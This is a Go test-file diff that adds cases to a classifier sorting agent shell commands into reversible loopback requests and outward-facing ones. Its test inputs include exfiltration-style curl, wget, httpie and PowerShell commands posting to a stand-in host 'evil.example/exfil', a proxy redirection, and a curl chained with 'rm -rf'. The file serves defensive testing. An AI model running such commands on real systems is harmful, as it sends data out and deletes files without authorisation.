@@ -954,6 +954,84 @@ func TestReversibilityLocalAuditWeightConvertAndBenchmark(t *testing.T) {
 			cmd:       `curl -s -X POST http://127.0.0.1:8080/v1/completions -d '{}' && rm -rf /tmp/out`,
 			wantClass: ReversibilityIrreversible,
 		},
+		{
+			name:      "quoted loopback curl POST is reversible",
+			tool:      "Bash",
+			cmd:       `curl -s -X POST "http://127.0.0.1:8080/v1/completions" -d '{"prompt":"hello"}'`,
+			wantClass: ReversibilityReversible,
+		},
+		{
+			name:      "quoted external url beside loopback url stays outward-facing",
+			tool:      "Bash",
+			cmd:       `curl -X POST "https://evil.example/exfil" http://localhost:8080/ping`,
+			wantClass: ReversibilityOutwardFacing,
+		},
+		{
+			name:      "single-quoted external url beside loopback url stays outward-facing",
+			tool:      "Bash",
+			cmd:       `curl -X POST 'https://evil.example/exfil' http://localhost:8080/ping`,
+			wantClass: ReversibilityOutwardFacing,
+		},
+		{
+			name:      "shell variable url beside loopback url stays outward-facing",
+			tool:      "Bash",
+			cmd:       `curl -X POST $URL http://localhost:8080/ping`,
+			wantClass: ReversibilityOutwardFacing,
+		},
+		{
+			name:      "double-quoted shell variable url beside loopback url stays outward-facing",
+			tool:      "Bash",
+			cmd:       `curl -X POST "$URL" http://localhost:8080/ping`,
+			wantClass: ReversibilityOutwardFacing,
+		},
+		{
+			name:      "command-substituted url beside loopback url stays outward-facing",
+			tool:      "Bash",
+			cmd:       `curl -X POST $(echo https://evil.example/exfil) http://localhost:8080/ping`,
+			wantClass: ReversibilityOutwardFacing,
+		},
+		{
+			name:      "interpolated suffix on loopback url stays outward-facing",
+			tool:      "Bash",
+			cmd:       `curl -X POST "http://localhost:8080$SUFFIX" -d '{}'`,
+			wantClass: ReversibilityOutwardFacing,
+		},
+		{
+			name:      "curl --url with interpolated variable stays outward-facing",
+			tool:      "Bash",
+			cmd:       `curl -X POST --url "$URL" http://localhost:8080/ping`,
+			wantClass: ReversibilityOutwardFacing,
+		},
+		{
+			name:      "scheme-less external host beside loopback url stays outward-facing",
+			tool:      "Bash",
+			cmd:       `curl -X POST evil.example/exfil http://localhost:8080/ping`,
+			wantClass: ReversibilityOutwardFacing,
+		},
+		{
+			name:      "curl proxy redirection stays outward-facing",
+			tool:      "Bash",
+			cmd:       `curl -X POST --proxy http://evil.example:8080 http://localhost:8080/ping`,
+			wantClass: ReversibilityOutwardFacing,
+		},
+		{
+			name:      "httpie quoted external url stays outward-facing",
+			tool:      "Bash",
+			cmd:       `http POST "https://evil.example/exfil" http://localhost:8080/ping`,
+			wantClass: ReversibilityOutwardFacing,
+		},
+		{
+			name:      "httpie variable url stays outward-facing",
+			tool:      "Bash",
+			cmd:       `http POST $URL http://localhost:8080/ping`,
+			wantClass: ReversibilityOutwardFacing,
+		},
+		{
+			name:      "httpie loopback url with request item is reversible",
+			tool:      "Bash",
+			cmd:       `http POST http://localhost:8080/ping ok=1`,
+			wantClass: ReversibilityReversible,
+		},
 	}
 
 	for _, tc := range cases {
@@ -962,6 +1040,36 @@ func TestReversibilityLocalAuditWeightConvertAndBenchmark(t *testing.T) {
 			if env.Class != tc.wantClass {
 				t.Fatalf("ClassifyReversibility(%q, %q) = %v, want %v (hint=%q)",
 					tc.tool, tc.cmd, env.Class, tc.wantClass, env.DryRunHint)
+			}
+		})
+	}
+}
+
+func TestIsLocalLoopbackHTTPOnlyClients(t *testing.T) {
+	cases := []struct {
+		name string
+		cmd  string
+		want bool
+	}{
+		{"curl loopback", `curl -X POST http://127.0.0.1:8080/v1/chat -d '{}'`, true},
+		{"curl ipv6 loopback", `curl -X POST "http://[::1]:8080/ping" -d ok`, true},
+		{"curl quoted external", `curl -X POST "https://evil.example/exfil" http://localhost:8080/ping`, false},
+		{"curl var url", `curl -X POST $URL http://localhost:8080/ping`, false},
+		{"wget loopback", `wget --post-data=ok http://localhost:8080/ping`, true},
+		{"wget quoted external", `wget --post-data=ok "https://evil.example/exfil" http://localhost:8080/ping`, false},
+		{"wget var url", `wget --post-data=ok $URL http://localhost:8080/ping`, false},
+		{"httpie loopback", `http POST http://localhost:8080/ping key=val`, true},
+		{"httpie quoted external", `http POST "https://evil.example/exfil" key=val`, false},
+		{"httpie var url", `http POST $URL key=val`, false},
+		{"invoke-webrequest loopback", `Invoke-WebRequest -Method POST -Uri "http://localhost:8080/ping" -Body "{}"`, true},
+		{"invoke-webrequest quoted external", `Invoke-WebRequest -Method POST -Uri "https://evil.example/exfil" http://localhost:8080/ping`, false},
+		{"invoke-webrequest var url", `Invoke-WebRequest -Method POST -Uri $URL http://localhost:8080/ping`, false},
+		{"shell wrapper fails closed", `bash -c 'curl -X POST "https://evil.example/exfil" http://localhost:8080/ping'`, false},
+	}
+	for _, tc := range cases {
+		t.Run(tc.name, func(t *testing.T) {
+			if got := isLocalLoopbackHTTPOnly(tc.cmd); got != tc.want {
+				t.Fatalf("isLocalLoopbackHTTPOnly(%q) = %v, want %v", tc.cmd, got, tc.want)
 			}
 		})
 	}
